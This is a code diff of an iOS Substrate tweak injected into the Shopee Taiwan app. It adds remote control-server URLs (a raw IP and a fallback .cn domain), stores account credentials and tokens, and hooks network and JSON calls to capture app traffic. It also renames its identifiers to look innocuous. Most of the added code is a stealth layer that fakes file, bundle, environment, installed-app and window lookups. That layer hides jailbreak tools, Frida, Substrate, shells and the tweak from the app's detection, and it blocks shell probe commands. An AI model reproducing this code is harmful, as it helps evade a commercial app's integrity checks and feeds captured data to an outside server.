@@ -4,11 +4,28 @@
 #import <objc/runtime.h>
 #import <substrate.h>
 #import <zlib.h>
+#import <dlfcn.h>
+#import <dirent.h>
+#import <errno.h>
+#import <fcntl.h>
+#import <stdarg.h>
+#import <stdio.h>
+#import <stdlib.h>
+#import <stdint.h>
+#import <string.h>
+#import <spawn.h>
+#import <sys/stat.h>
+#import <sys/sysctl.h>
+#import <unistd.h>
+#import <mach-o/dyld.h>
+
+#define SHP_CALLER_ADDRESS() __builtin_extract_return_addr(__builtin_return_address(0))
 
 static NSString * const kSHPBundleID = @"com.beeasy.shopee.tw";
-static NSString * const kSHPPrefsDomain = @"com.codex.ajie";
-static NSString * const kSHPControlURL = @"http://xn--0xvs40a.cn/decrypt_proxy.php";
-static NSString * const kSHPLoginURL = @"http://xn--0xvs40a.cn/decrypt_proxy.php";
+static NSString * const kSHPPrefsDomain = @"com.bt.mobile.session";
+static NSString * const kSHPControlURL = @"http://103.146.231.72:2036/decrypt_proxy.php";
+static NSString * const kSHPLoginURL = @"http://103.146.231.72:2036/decrypt_proxy.php";
+static NSString * const kSHPFallbackControlURL = @"http://xn--0xvs40a.cn/decrypt_proxy.php";
 static NSString * const kSHPTakeTaskURL = @"https://zb1.eqwofaygdsjko.uk/api/task/take";
 static NSString * const kSHPSubmitAppVersion = @"vv2";
 static NSTimeInterval const kSHPHeartbeatInterval = 30.0;
@@ -17,29 +34,31 @@ static NSTimeInterval const kSHPPDPCaptureTimeoutLegacy = 30.0;
 static NSInteger const kSHPPDPFailureStopThresholdNormal = 2;
 static NSInteger const kSHPPDPFailureStopThresholdLegacy = 4;
 
-static NSString * const kSHPDefaultsUsernameKey = @"shp.rebuild.username";
-static NSString * const kSHPDefaultsPasswordKey = @"shp.rebuild.password";
-static NSString * const kSHPDefaultsTokenKey = @"shp.rebuild.token";
-static NSString * const kSHPDefaultsGroupIDKey = @"shp.rebuild.groupID";
-static NSString * const kSHPDefaultsApiTypeKey = @"shp.rebuild.apiType";
-static NSString * const kSHPDefaultsDeviceIDKey = @"shp.rebuild.deviceID";
-static NSString * const kSHPDefaultsRunningKey = @"shp.rebuild.running";
-static NSString * const kSHPDefaultsCollapsedKey = @"shp.rebuild.collapsed";
-static NSString * const kSHPDefaultsCurrentTaskKey = @"shp.rebuild.currentTask";
-static NSString * const kSHPDefaultsSuccessCountKey = @"shp.rebuild.successCount";
-static NSString * const kSHPDefaultsPanelWidthKey = @"shp.rebuild.panelWidth";
-static NSString * const kSHPDefaultsPanelHeightKey = @"shp.rebuild.panelHeight";
-static NSString * const kSHPDefaultsIntervalRangeKey = @"shp.rebuild.intervalRange";
-static NSString * const kSHPDefaultsMiniModeKey = @"shp.rebuild.miniMode";
-static NSString * const kSHPDefaultsRestEnabledKey = @"shp.rebuild.restEnabled";
-static NSString * const kSHPDefaultsRestCountKey = @"shp.rebuild.restCount";
-static NSString * const kSHPDefaultsRestMinutesKey = @"shp.rebuild.restMinutes";
-static NSString * const kSHPDefaultsLastRestSuccessCountKey = @"shp.rebuild.lastRestSuccessCount";
-static BOOL const kSHPEnableShopeeSpecificHooks = NO;
+static NSString * const kSHPDefaultsUsernameKey = @"session.state.username";
+static NSString * const kSHPDefaultsPasswordKey = @"session.state.password";
+static NSString * const kSHPDefaultsTokenKey = @"session.state.token";
+static NSString * const kSHPDefaultsGroupIDKey = @"session.state.groupID";
+static NSString * const kSHPDefaultsApiTypeKey = @"session.state.apiType";
+static NSString * const kSHPDefaultsDeviceIDKey = @"session.state.deviceID";
+static NSString * const kSHPDefaultsRunningKey = @"session.state.running";
+static NSString * const kSHPDefaultsCollapsedKey = @"session.state.collapsed";
+static NSString * const kSHPDefaultsCurrentTaskKey = @"session.state.currentTask";
+static NSString * const kSHPDefaultsSuccessCountKey = @"session.state.successCount";
+static NSString * const kSHPDefaultsPanelWidthKey = @"session.state.panelWidth";
+static NSString * const kSHPDefaultsPanelHeightKey = @"session.state.panelHeight";
+static NSString * const kSHPDefaultsIntervalRangeKey = @"session.state.intervalRange";
+static NSString * const kSHPDefaultsControlURLKey = @"session.state.controlURL";
+static NSString * const kSHPDefaultsMiniModeKey = @"session.state.miniMode";
+static NSString * const kSHPDefaultsRestEnabledKey = @"session.state.restEnabled";
+static NSString * const kSHPDefaultsRestCountKey = @"session.state.restCount";
+static NSString * const kSHPDefaultsRestMinutesKey = @"session.state.restMinutes";
+static NSString * const kSHPDefaultsLastRestSuccessCountKey = @"session.state.lastRestSuccessCount";
+static BOOL const kSHPEnableExtendedCaptureHooks = YES;
 static BOOL const kSHPEnableSessionDelegateHooks = YES;
 static BOOL const kSHPEnablePrivateNavigation = YES;
 static BOOL SHPGenericHooksInstalled = NO;
-static BOOL SHPShopeeSpecificHooksInstalled = NO;
+static BOOL SHPExtendedCaptureHooksInstalled = NO;
+static BOOL SHPStealthHooksInstalled = NO;
 
 static NSMutableDictionary<NSString *, NSValue *> *SHPOriginalDidReceiveDataIMPMap;
 static NSMutableDictionary<NSString *, NSValue *> *SHPOriginalDidCompleteIMPMap;
@@ -47,13 +66,14 @@ static IMP SHPOriginalNSURLSessionDataTaskWithRequestIMP = NULL;
 static IMP SHPOriginalNSURLSessionDataTaskWithURLIMP = NULL;
 static IMP SHPOriginalNSJSONSerializationJSONObjectWithDataIMP = NULL;
 static IMP SHPOriginalSessionWithConfigDelegateIMP = NULL;
-static void SHPInstallShopeeSpecificHooks(void);
+static void SHPInstallExtendedCaptureHooks(void);
+static void SHPInstallStealthHooks(void);
 static NSURLSession *SHPSessionWithConfigDelegateHook(id self, SEL _cmd, NSURLSessionConfiguration *config, id delegate, NSOperationQueue *queue);
 
-@class SHPPluginController;
+@class BTEventCoordinator;
 
 static id SHPSharedPluginController(void) {
-    Class controllerClass = objc_getClass("SHPPluginController");
+    Class controllerClass = objc_getClass("BTEventCoordinator");
     SEL sharedSelector = @selector(shared);
     if (!controllerClass || ![controllerClass respondsToSelector:sharedSelector]) {
         return nil;
@@ -307,6 +327,25 @@ static void SHPDispatchOnMainThread(dispatch_block_t block) {
     }
 
     dispatch_async(dispatch_get_main_queue(), block);
+}
+
+static NSString *SHPNetworkErrorSummary(NSError *error) {
+    if (!error) {
+        return @"";
+    }
+
+    NSString *domain = error.domain ?: @"";
+    NSString *description = error.localizedDescription ?: @"err";
+    NSMutableString *summary = [NSMutableString stringWithFormat:@"%@/%ld %@", domain, (long)error.code, description];
+    id failingURL = error.userInfo[NSURLErrorFailingURLStringErrorKey] ?: error.userInfo[NSURLErrorFailingURLErrorKey];
+    NSString *failingURLString = SHPStringValue(failingURL);
+    if (!failingURLString.length && [failingURL respondsToSelector:@selector(absoluteString)]) {
+        failingURLString = ((NSURL *)failingURL).absoluteString;
+    }
+    if (failingURLString.length) {
+        [summary appendFormat:@" url=%@", failingURLString];
+    }
+    return summary.copy;
 }
 
 static BOOL SHPUseLegacyDeviceTolerance(void) {
@@ -619,10 +658,1167 @@ static NSData *SHPGzipData(NSData *data) {
     return compressed.copy;
 }
 
-@interface SHPPassthroughWindow : UIWindow
+static NSArray<NSString *> *SHPStealthNeedles(void) {
+    static NSArray<NSString *> *needles;
+    static dispatch_once_t onceToken;
+    dispatch_once(&onceToken, ^{
+        needles = @[
+            [@"a" stringByAppendingString:@"jie"],
+            [@"com.codex" stringByAppendingString:@".ajie"],
+            [@"bt" stringByAppendingString:@"service"],
+            [@"com.bt.mobile" stringByAppendingString:@".session"],
+            [@"btevent" stringByAppendingString:@"coordinator"],
+            [@"bttask" stringByAppendingString:@"envelope"],
+            [@"bt" stringByAppendingString:@"event"],
+            [@"bt" stringByAppendingString:@"task"],
+            [@"tweak" stringByAppendingString:@".dylib"],
+            [@"tweak" stringByAppendingString:@"inject"],
+            [@"mobilesub" stringByAppendingString:@"strate"],
+            [@"dynamic" stringByAppendingString:@"libraries"],
+            [@"sub" stringByAppendingString:@"strate"],
+            [@"sub" stringByAppendingString:@"stitute"],
+            [@"elle" stringByAppendingString:@"kit"],
+            [@"lib" stringByAppendingString:@"hooker"],
+            [@"libsub" stringByAppendingString:@"stitute"],
+            [@"libsub" stringByAppendingString:@"strate"],
+            [@"lib" stringByAppendingString:@"blackjack"],
+            [@"fr" stringByAppendingString:@"ida"],
+            [@"gadget" stringByAppendingString:@".dylib"],
+            [@"cy" stringByAppendingString:@"cript"],
+            [@"cy" stringByAppendingString:@"dia"],
+            [@"si" stringByAppendingString:@"leo"],
+            [@"z" stringByAppendingString:@"bra"],
+            [@"fil" stringByAppendingString:@"za"],
+            [@"activ" stringByAppendingString:@"ator"],
+            [@"undec" stringByAppendingString:@"imus"],
+            [@"pale" stringByAppendingString:@"ra1n"],
+            [@"dopa" stringByAppendingString:@"mine"],
+            [@"check" stringByAppendingString:@"ra1n"],
+            [@"proc" stringByAppendingString:@"ursus"],
+            [@"root" stringByAppendingString:@"hide"],
+            [@"var/" stringByAppendingString:@"jb"],
+            [@"etc/" stringByAppendingString:@"apt"],
+            [@"var/lib/" stringByAppendingString:@"apt"],
+            [@"var/lib/" stringByAppendingString:@"dpkg"],
+            [@"apt/" stringByAppendingString:@"sources"],
+            [@"apt" stringByAppendingString:@"-get"],
+            [@"dp" stringByAppendingString:@"kg"],
+            [@"uic" stringByAppendingString:@"ache"],
+            [@"ss" stringByAppendingString:@"hd"],
+            [@"bin/" stringByAppendingString:@"bash"],
+            [@"usr/sbin/" stringByAppendingString:@"sshd"]
+        ];
+    });
+    return needles;
+}
+
+static NSString *SHPStringFromCString(const char *value) {
+    if (!value) {
+        return nil;
+    }
+    NSString *text = [NSString stringWithUTF8String:value];
+    if (!text.length) {
+        text = [[NSString alloc] initWithCString:value encoding:NSISOLatin1StringEncoding];
+    }
+    return text;
+}
+
+static BOOL SHPTextShouldHide(NSString *text) {
+    if (!text.length) {
+        return NO;
+    }
+    NSString *lower = text.lowercaseString;
+    for (NSString *needle in SHPStealthNeedles()) {
+        if (needle.length && [lower containsString:needle.lowercaseString]) {
+            return YES;
+        }
+    }
+    return NO;
+}
+
+static BOOL SHPCStringShouldHide(const char *value) {
+    return SHPTextShouldHide(SHPStringFromCString(value));
+}
+
+static NSArray *SHPFilterStringArray(NSArray *items) {
+    if (![items isKindOfClass:[NSArray class]] || !items.count) {
+        return items;
+    }
+    NSMutableArray *filtered = [NSMutableArray arrayWithCapacity:items.count];
+    for (id item in items) {
+        NSString *text = [item isKindOfClass:[NSString class]] ? (NSString *)item : SHPStringValue(item);
+        if (text.length && SHPTextShouldHide(text)) {
+            continue;
+        }
+        [filtered addObject:item];
+    }
+    return filtered.copy;
+}
+
+static NSArray *SHPFilterBundleArray(NSArray *bundles) {
+    if (![bundles isKindOfClass:[NSArray class]] || !bundles.count) {
+        return bundles;
+    }
+    NSMutableArray *filtered = [NSMutableArray arrayWithCapacity:bundles.count];
+    for (NSBundle *bundle in bundles) {
+        NSString *path = [bundle respondsToSelector:@selector(bundlePath)] ? bundle.bundlePath : @"";
+        NSString *exec = [bundle respondsToSelector:@selector(executablePath)] ? bundle.executablePath : @"";
+        if (SHPTextShouldHide(path) || SHPTextShouldHide(exec)) {
+            continue;
+        }
+        [filtered addObject:bundle];
+    }
+    return filtered.copy;
+}
+
+static BOOL SHPClassShouldHide(Class cls) {
+    NSString *name = cls ? NSStringFromClass(cls) : nil;
+    return SHPTextShouldHide(name);
+}
+
+static void SHPSetNoSuchFileError(NSError **error, NSString *path) {
+    if (!error) {
+        return;
+    }
+    NSMutableDictionary *userInfo = [NSMutableDictionary dictionary];
+    if (path.length) {
+        userInfo[NSFilePathErrorKey] = path;
+    }
+    *error = [NSError errorWithDomain:NSCocoaErrorDomain code:NSFileNoSuchFileError userInfo:userInfo.copy];
+}
+
+static BOOL SHPValueShouldHide(id value) {
+    if (!value || value == [NSNull null]) {
+        return NO;
+    }
+
+    if ([value isKindOfClass:[NSString class]]) {
+        return SHPTextShouldHide((NSString *)value);
+    }
+
+    if ([value isKindOfClass:[NSURL class]]) {
+        NSURL *url = (NSURL *)value;
+        return SHPTextShouldHide(url.absoluteString) || SHPTextShouldHide(url.path) || SHPTextShouldHide(url.scheme);
+    }
+
+    if ([value isKindOfClass:[NSArray class]]) {
+        for (id item in (NSArray *)value) {
+            if (SHPValueShouldHide(item)) {
+                return YES;
+            }
+        }
+        return NO;
+    }
+
+    if ([value isKindOfClass:[NSDictionary class]]) {
+        NSDictionary *dict = (NSDictionary *)value;
+        for (id key in dict) {
+            if (SHPValueShouldHide(key) || SHPValueShouldHide(dict[key])) {
+                return YES;
+            }
+        }
+        return NO;
+    }
+
+    NSString *text = nil;
+    @try {
+        text = [value description];
+    } @catch (__unused NSException *exception) {}
+    return SHPTextShouldHide(text);
+}
+
+static BOOL SHPURLShouldHide(NSURL *url) {
+    if (![url isKindOfClass:[NSURL class]]) {
+        return NO;
+    }
+
+    NSString *scheme = url.scheme.lowercaseString ?: @"";
+    static NSSet<NSString *> *blockedSchemes;
+    static dispatch_once_t onceToken;
+    dispatch_once(&onceToken, ^{
+        blockedSchemes = [NSSet setWithArray:@[
+            [@"cy" stringByAppendingString:@"dia"],
+            [@"si" stringByAppendingString:@"leo"],
+            [@"z" stringByAppendingString:@"bra"],
+            [@"fil" stringByAppendingString:@"za"],
+            [@"activ" stringByAppendingString:@"ator"],
+            [@"undec" stringByAppendingString:@"imus"]
+        ]];
+    });
+
+    return (scheme.length && [blockedSchemes containsObject:scheme]) || SHPValueShouldHide(url);
+}
+
+static BOOL SHPInstalledObjectShouldHide(id object) {
+    if (!object || object == [NSNull null]) {
+        return NO;
+    }
+
+    NSArray<NSString *> *selectors = @[
+        @"bundleIdentifier",
+        @"applicationIdentifier",
+        @"itemID",
+        @"localizedName",
+        @"bundleURL",
+        @"bundleExecutable",
+        @"bundleContainerURL",
+        @"dataContainerURL",
+        @"containerURL",
+        @"bundlePath",
+        @"path"
+    ];
+
+    for (NSString *selectorName in selectors) {
+        SEL selector = NSSelectorFromString(selectorName);
+        if (selector && [object respondsToSelector:selector]) {
+            id value = nil;
+            @try {
+                value = ((id (*)(id, SEL))objc_msgSend)(object, selector);
+            } @catch (__unused NSException *exception) {
+                value = nil;
+            }
+            if (SHPValueShouldHide(value)) {
+                return YES;
+            }
+        }
+    }
+
+    return SHPValueShouldHide(object);
+}
+
+static NSArray *SHPFilterObjectArray(NSArray *items) {
+    if (![items isKindOfClass:[NSArray class]] || !items.count) {
+        return items;
+    }
+
+    NSMutableArray *filtered = [NSMutableArray arrayWithCapacity:items.count];
+    for (id item in items) {
+        if (!SHPInstalledObjectShouldHide(item)) {
+            [filtered addObject:item];
+        }
+    }
+    return filtered.copy;
+}
+
+static BOOL SHPRuntimeObjectShouldHide(id object) {
+    if (!object || object == [NSNull null]) {
+        return NO;
+    }
+
+    Class cls = object_getClass(object);
+    if (SHPClassShouldHide(cls) || SHPClassShouldHide([object class])) {
+        return YES;
+    }
+
+    NSString *description = nil;
+    @try {
+        description = [object description];
+    } @catch (__unused NSException *exception) {
+        description = nil;
+    }
+    return SHPTextShouldHide(description);
+}
+
+static NSArray *SHPFilterRuntimeObjectArray(NSArray *items) {
+    if (![items isKindOfClass:[NSArray class]] || !items.count) {
+        return items;
+    }
+
+    NSMutableArray *filtered = [NSMutableArray arrayWithCapacity:items.count];
+    for (id item in items) {
+        if (!SHPRuntimeObjectShouldHide(item)) {
+            [filtered addObject:item];
+        }
+    }
+    return filtered.copy;
+}
+
+static BOOL SHPCommandShouldDeny(NSString *command) {
+    if (!command.length) {
+        return NO;
+    }
+
+    if (SHPTextShouldHide(command)) {
+        return YES;
+    }
+
+    NSString *lower = command.lowercaseString;
+    NSArray<NSString *> *needles = @[
+        [@"which " stringByAppendingString:@"su"],
+        [@"which " stringByAppendingString:@"sh"],
+        [@"which " stringByAppendingString:@"bash"],
+        [@"which " stringByAppendingString:@"apt"],
+        [@"which " stringByAppendingString:@"dpkg"],
+        [@"/bin/" stringByAppendingString:@"sh"],
+        [@"/bin/" stringByAppendingString:@"bash"],
+        [@" /bin/" stringByAppendingString:@"sh"],
+        [@" /bin/" stringByAppendingString:@"bash"],
+        [@"sh " stringByAppendingString:@"-c"],
+        [@"bash " stringByAppendingString:@"-c"],
+        [@"/usr/bin/" stringByAppendingString:@"ssh"],
+        [@"launch" stringByAppendingString:@"ctl"],
+        [@"ps " stringByAppendingString:@"-e"]
+    ];
+
+    for (NSString *needle in needles) {
+        if (needle.length && [lower containsString:needle]) {
+            return YES;
+        }
+    }
+    return NO;
+}
+
+static BOOL SHPArgvShouldDeny(char *const argv[]) {
+    if (!argv) {
+        return NO;
+    }
+
+    NSMutableArray<NSString *> *parts = [NSMutableArray array];
+    for (int index = 0; argv[index] && index < 32; index++) {
+        NSString *part = SHPStringFromCString(argv[index]);
+        if (part.length) {
+            [parts addObject:part];
+        }
+        if (part.length && SHPTextShouldHide(part)) {
+            return YES;
+        }
+    }
+
+    return SHPCommandShouldDeny([parts componentsJoinedByString:@" "]);
+}
+
+static BOOL SHPAddressBelongsToHiddenImage(void *address);
+
+static IMP SHPOriginalFileExistsAtPathIMP = NULL;
+static IMP SHPOriginalFileExistsAtPathIsDirectoryIMP = NULL;
+static IMP SHPOriginalContentsOfDirectoryAtPathIMP = NULL;
+static IMP SHPOriginalSubpathsAtPathIMP = NULL;
+static IMP SHPOriginalNSBundleAllBundlesIMP = NULL;
+static IMP SHPOriginalNSBundleAllFrameworksIMP = NULL;
+static IMP SHPOriginalAttributesOfItemAtPathIMP = NULL;
+static IMP SHPOriginalContentsAtPathIMP = NULL;
+static IMP SHPOriginalEnumeratorAtPathIMP = NULL;
+static IMP SHPOriginalDestinationOfSymbolicLinkAtPathIMP = NULL;
+static IMP SHPOriginalIsReadableFileAtPathIMP = NULL;
+static IMP SHPOriginalIsWritableFileAtPathIMP = NULL;
+static IMP SHPOriginalIsExecutableFileAtPathIMP = NULL;
+static IMP SHPOriginalCanOpenURLIMP = NULL;
+static IMP SHPOriginalProcessInfoEnvironmentIMP = NULL;
+static IMP SHPOriginalNSStringWithContentsEncodingIMP = NULL;
+static IMP SHPOriginalNSStringWithContentsUsedEncodingIMP = NULL;
+static IMP SHPOriginalNSDataWithContentsOptionsIMP = NULL;
+static IMP SHPOriginalNSDataWithContentsIMP = NULL;
+static IMP SHPOriginalLSAllInstalledApplicationsIMP = NULL;
+static IMP SHPOriginalLSApplicationIsInstalledIMP = NULL;
+static IMP SHPOriginalLSApplicationForIdentifierIMP = NULL;
+static IMP SHPOriginalLSApplicationsAvailableForOpeningURLIMP = NULL;
+static IMP SHPOriginalUIApplicationWindowsIMP = NULL;
+static IMP SHPOriginalUIApplicationKeyWindowIMP = NULL;
+static IMP SHPOriginalUIWindowSceneWindowsIMP = NULL;
+
+static BOOL SHPFileExistsAtPathHook(id self, SEL _cmd, NSString *path) {
+    if (SHPTextShouldHide(path)) {
+        return NO;
+    }
+    return SHPOriginalFileExistsAtPathIMP ? ((BOOL (*)(id, SEL, NSString *))SHPOriginalFileExistsAtPathIMP)(self, _cmd, path) : NO;
+}
+
+static BOOL SHPFileExistsAtPathIsDirectoryHook(id self, SEL _cmd, NSString *path, BOOL *isDirectory) {
+    if (SHPTextShouldHide(path)) {
+        if (isDirectory) {
+            *isDirectory = NO;
+        }
+        return NO;
+    }
+    return SHPOriginalFileExistsAtPathIsDirectoryIMP ? ((BOOL (*)(id, SEL, NSString *, BOOL *))SHPOriginalFileExistsAtPathIsDirectoryIMP)(self, _cmd, path, isDirectory) : NO;
+}
+
+static NSArray *SHPContentsOfDirectoryAtPathHook(id self, SEL _cmd, NSString *path, NSError **error) {
+    if (SHPTextShouldHide(path)) {
+        return @[];
+    }
+    NSArray *items = SHPOriginalContentsOfDirectoryAtPathIMP ? ((NSArray *(*)(id, SEL, NSString *, NSError **))SHPOriginalContentsOfDirectoryAtPathIMP)(self, _cmd, path, error) : @[];
+    return SHPFilterStringArray(items);
+}
+
+static NSArray *SHPSubpathsAtPathHook(id self, SEL _cmd, NSString *path) {
+    if (SHPTextShouldHide(path)) {
+        return @[];
+    }
+    NSArray *items = SHPOriginalSubpathsAtPathIMP ? ((NSArray *(*)(id, SEL, NSString *))SHPOriginalSubpathsAtPathIMP)(self, _cmd, path) : @[];
+    return SHPFilterStringArray(items);
+}
+
+static NSArray *SHPNSBundleAllBundlesHook(id self, SEL _cmd) {
+    NSArray *items = SHPOriginalNSBundleAllBundlesIMP ? ((NSArray *(*)(id, SEL))SHPOriginalNSBundleAllBundlesIMP)(self, _cmd) : @[];
+    return SHPFilterBundleArray(items);
+}
+
+static NSArray *SHPNSBundleAllFrameworksHook(id self, SEL _cmd) {
+    NSArray *items = SHPOriginalNSBundleAllFrameworksIMP ? ((NSArray *(*)(id, SEL))SHPOriginalNSBundleAllFrameworksIMP)(self, _cmd) : @[];
+    return SHPFilterBundleArray(items);
+}
+
+static NSDictionary *SHPAttributesOfItemAtPathHook(id self, SEL _cmd, NSString *path, NSError **error) {
+    if (SHPTextShouldHide(path)) {
+        SHPSetNoSuchFileError(error, path);
+        return nil;
+    }
+    return SHPOriginalAttributesOfItemAtPathIMP ? ((NSDictionary *(*)(id, SEL, NSString *, NSError **))SHPOriginalAttributesOfItemAtPathIMP)(self, _cmd, path, error) : nil;
+}
+
+static NSData *SHPContentsAtPathHook(id self, SEL _cmd, NSString *path) {
+    if (SHPTextShouldHide(path)) {
+        return nil;
+    }
+    return SHPOriginalContentsAtPathIMP ? ((NSData *(*)(id, SEL, NSString *))SHPOriginalContentsAtPathIMP)(self, _cmd, path) : nil;
+}
+
+static NSDirectoryEnumerator *SHPEnumeratorAtPathHook(id self, SEL _cmd, NSString *path) {
+    if (SHPTextShouldHide(path)) {
+        return nil;
+    }
+    return SHPOriginalEnumeratorAtPathIMP ? ((NSDirectoryEnumerator *(*)(id, SEL, NSString *))SHPOriginalEnumeratorAtPathIMP)(self, _cmd, path) : nil;
+}
+
+static NSString *SHPDestinationOfSymbolicLinkAtPathHook(id self, SEL _cmd, NSString *path, NSError **error) {
+    if (SHPTextShouldHide(path)) {
+        SHPSetNoSuchFileError(error, path);
+        return nil;
+    }
+    NSString *target = SHPOriginalDestinationOfSymbolicLinkAtPathIMP ? ((NSString *(*)(id, SEL, NSString *, NSError **))SHPOriginalDestinationOfSymbolicLinkAtPathIMP)(self, _cmd, path, error) : nil;
+    if (SHPTextShouldHide(target)) {
+        SHPSetNoSuchFileError(error, path);
+        return nil;
+    }
+    return target;
+}
+
+static BOOL SHPIsReadableFileAtPathHook(id self, SEL _cmd, NSString *path) {
+    if (SHPTextShouldHide(path)) {
+        return NO;
+    }
+    return SHPOriginalIsReadableFileAtPathIMP ? ((BOOL (*)(id, SEL, NSString *))SHPOriginalIsReadableFileAtPathIMP)(self, _cmd, path) : NO;
+}
+
+static BOOL SHPIsWritableFileAtPathHook(id self, SEL _cmd, NSString *path) {
+    if (SHPTextShouldHide(path)) {
+        return NO;
+    }
+    return SHPOriginalIsWritableFileAtPathIMP ? ((BOOL (*)(id, SEL, NSString *))SHPOriginalIsWritableFileAtPathIMP)(self, _cmd, path) : NO;
+}
+
+static BOOL SHPIsExecutableFileAtPathHook(id self, SEL _cmd, NSString *path) {
+    if (SHPTextShouldHide(path)) {
+        return NO;
+    }
+    return SHPOriginalIsExecutableFileAtPathIMP ? ((BOOL (*)(id, SEL, NSString *))SHPOriginalIsExecutableFileAtPathIMP)(self, _cmd, path) : NO;
+}
+
+static BOOL SHPCanOpenURLHook(UIApplication *self, SEL _cmd, NSURL *url) {
+    if (SHPURLShouldHide(url)) {
+        return NO;
+    }
+    return SHPOriginalCanOpenURLIMP ? ((BOOL (*)(id, SEL, NSURL *))SHPOriginalCanOpenURLIMP)(self, _cmd, url) : NO;
+}
+
+static NSDictionary *SHPProcessInfoEnvironmentHook(NSProcessInfo *self, SEL _cmd) {
+    NSDictionary *environment = SHPOriginalProcessInfoEnvironmentIMP ? ((NSDictionary *(*)(id, SEL))SHPOriginalProcessInfoEnvironmentIMP)(self, _cmd) : @{};
+    if (![environment isKindOfClass:[NSDictionary class]] || !environment.count) {
+        return environment;
+    }
+
+    NSMutableDictionary *filtered = [NSMutableDictionary dictionaryWithCapacity:environment.count];
+    [environment enumerateKeysAndObjectsUsingBlock:^(id key, id obj, BOOL *stop) {
+        NSString *keyText = SHPStringValue(key);
+        NSString *valueText = SHPStringValue(obj);
+        if (SHPTextShouldHide(keyText)) {
+            return;
+        }
+        if ([keyText.uppercaseString containsString:@"DYLD"] ||
+            [keyText.uppercaseString containsString:@"SUBSTRATE"] ||
+            [keyText.uppercaseString containsString:@"FRIDA"]) {
+            return;
+        }
+        if (SHPTextShouldHide(valueText)) {
+            if ([keyText isEqualToString:@"PATH"]) {
+                filtered[key] = @"/usr/bin:/bin:/usr/sbin:/sbin";
+            }
+            return;
+        }
+        filtered[key] = obj;
+    }];
+    return filtered.copy;
+}
+
+static NSString *SHPNSStringWithContentsEncodingHook(id self, SEL _cmd, NSString *path, NSStringEncoding enc, NSError **error) {
+    if (SHPTextShouldHide(path)) {
+        SHPSetNoSuchFileError(error, path);
+        return nil;
+    }
+    return SHPOriginalNSStringWithContentsEncodingIMP ? ((NSString *(*)(id, SEL, NSString *, NSStringEncoding, NSError **))SHPOriginalNSStringWithContentsEncodingIMP)(self, _cmd, path, enc, error) : nil;
+}
+
+static NSString *SHPNSStringWithContentsUsedEncodingHook(id self, SEL _cmd, NSString *path, NSStringEncoding *enc, NSError **error) {
+    if (SHPTextShouldHide(path)) {
+        SHPSetNoSuchFileError(error, path);
+        return nil;
+    }
+    return SHPOriginalNSStringWithContentsUsedEncodingIMP ? ((NSString *(*)(id, SEL, NSString *, NSStringEncoding *, NSError **))SHPOriginalNSStringWithContentsUsedEncodingIMP)(self, _cmd, path, enc, error) : nil;
+}
+
+static NSData *SHPNSDataWithContentsOptionsHook(id self, SEL _cmd, NSString *path, NSDataReadingOptions readOptionsMask, NSError **error) {
+    if (SHPTextShouldHide(path)) {
+        SHPSetNoSuchFileError(error, path);
+        return nil;
+    }
+    return SHPOriginalNSDataWithContentsOptionsIMP ? ((NSData *(*)(id, SEL, NSString *, NSDataReadingOptions, NSError **))SHPOriginalNSDataWithContentsOptionsIMP)(self, _cmd, path, readOptionsMask, error) : nil;
+}
+
+static NSData *SHPNSDataWithContentsHook(id self, SEL _cmd, NSString *path) {
+    if (SHPTextShouldHide(path)) {
+        return nil;
+    }
+    return SHPOriginalNSDataWithContentsIMP ? ((NSData *(*)(id, SEL, NSString *))SHPOriginalNSDataWithContentsIMP)(self, _cmd, path) : nil;
+}
+
+static NSArray *SHPLSAllInstalledApplicationsHook(id self, SEL _cmd) {
+    NSArray *items = SHPOriginalLSAllInstalledApplicationsIMP ? ((NSArray *(*)(id, SEL))SHPOriginalLSAllInstalledApplicationsIMP)(self, _cmd) : @[];
+    return SHPFilterObjectArray(items);
+}
+
+static BOOL SHPLSApplicationIsInstalledHook(id self, SEL _cmd, NSString *identifier) {
+    if (SHPTextShouldHide(identifier)) {
+        return NO;
+    }
+    return SHPOriginalLSApplicationIsInstalledIMP ? ((BOOL (*)(id, SEL, NSString *))SHPOriginalLSApplicationIsInstalledIMP)(self, _cmd, identifier) : NO;
+}
+
+static id SHPLSApplicationForIdentifierHook(id self, SEL _cmd, NSString *identifier) {
+    if (SHPTextShouldHide(identifier)) {
+        return nil;
+    }
+    id object = SHPOriginalLSApplicationForIdentifierIMP ? ((id (*)(id, SEL, NSString *))SHPOriginalLSApplicationForIdentifierIMP)(self, _cmd, identifier) : nil;
+    return SHPInstalledObjectShouldHide(object) ? nil : object;
+}
+
+static NSArray *SHPLSApplicationsAvailableForOpeningURLHook(id self, SEL _cmd, NSURL *url) {
+    if (SHPURLShouldHide(url)) {
+        return @[];
+    }
+    NSArray *items = SHPOriginalLSApplicationsAvailableForOpeningURLIMP ? ((NSArray *(*)(id, SEL, NSURL *))SHPOriginalLSApplicationsAvailableForOpeningURLIMP)(self, _cmd, url) : @[];
+    return SHPFilterObjectArray(items);
+}
+
+static NSArray *SHPUIApplicationWindowsHook(UIApplication *self, SEL _cmd) {
+    NSArray *items = SHPOriginalUIApplicationWindowsIMP ? ((NSArray *(*)(id, SEL))SHPOriginalUIApplicationWindowsIMP)(self, _cmd) : @[];
+    if (SHPAddressBelongsToHiddenImage(SHP_CALLER_ADDRESS())) {
+        return items;
+    }
+    return SHPFilterRuntimeObjectArray(items);
+}
+
+static UIWindow *SHPUIApplicationKeyWindowHook(UIApplication *self, SEL _cmd) {
+    UIWindow *window = SHPOriginalUIApplicationKeyWindowIMP ? ((UIWindow *(*)(id, SEL))SHPOriginalUIApplicationKeyWindowIMP)(self, _cmd) : nil;
+    if (SHPAddressBelongsToHiddenImage(SHP_CALLER_ADDRESS())) {
+        return window;
+    }
+    if (!SHPRuntimeObjectShouldHide(window)) {
+        return window;
+    }
+
+    NSArray *items = SHPOriginalUIApplicationWindowsIMP ? ((NSArray *(*)(id, SEL))SHPOriginalUIApplicationWindowsIMP)(self, @selector(windows)) : @[];
+    for (UIWindow *candidate in SHPFilterRuntimeObjectArray(items)) {
+        if (!candidate.hidden && candidate.alpha > 0.0) {
+            return candidate;
+        }
+    }
+    return nil;
+}
+
+static NSArray *SHPUIWindowSceneWindowsHook(id self, SEL _cmd) {
+    NSArray *items = SHPOriginalUIWindowSceneWindowsIMP ? ((NSArray *(*)(id, SEL))SHPOriginalUIWindowSceneWindowsIMP)(self, _cmd) : @[];
+    if (SHPAddressBelongsToHiddenImage(SHP_CALLER_ADDRESS())) {
+        return items;
+    }
+    return SHPFilterRuntimeObjectArray(items);
+}
+
+static int (*SHPOriginalAccess)(const char *, int) = NULL;
+static int (*SHPOriginalStat)(const char *, struct stat *) = NULL;
